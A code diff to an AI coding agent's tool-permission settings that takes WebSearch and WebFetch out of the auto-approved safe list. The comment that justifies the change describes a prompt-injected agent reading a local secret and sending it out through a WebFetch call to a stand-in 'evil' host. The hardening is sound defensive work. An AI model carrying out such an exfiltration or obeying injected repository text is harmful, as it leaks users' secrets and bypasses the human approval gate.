@@ -8,11 +8,20 @@ from __future__ import annotations
 
 import os
 
-# Read-only / non-destructive tools: auto-approved silently.
+# Read-only / local / non-destructive tools: auto-approved silently.
+#
+# NOTE: outbound-network tools (WebFetch, WebSearch) are deliberately NOT here.
+# "Read-only to the local filesystem" is not the same as "no outbound side
+# effect": WebFetch issues an attacker-controllable outbound request, so a
+# prompt-injected model (e.g. from a malicious file in the repo) could read a
+# local secret via Read and then exfiltrate it via WebFetch("https://evil/?d=…")
+# with no user-visible approval. Classifying them "risky" routes them through
+# the normal permission gate — surfaced for a spoken yes/no in default/plan, and
+# auto-approved only under explicit `auto` mode — instead of being silently
+# allowed in every mode.
 SAFE_TOOLS: frozenset[str] = frozenset({
     "Read", "Grep", "Glob", "LS",
     "TodoWrite", "NotebookRead",
-    "WebSearch", "WebFetch",
     "ToolSearch",  # loads tool schemas — pure metadata, runs nothing
 })
 
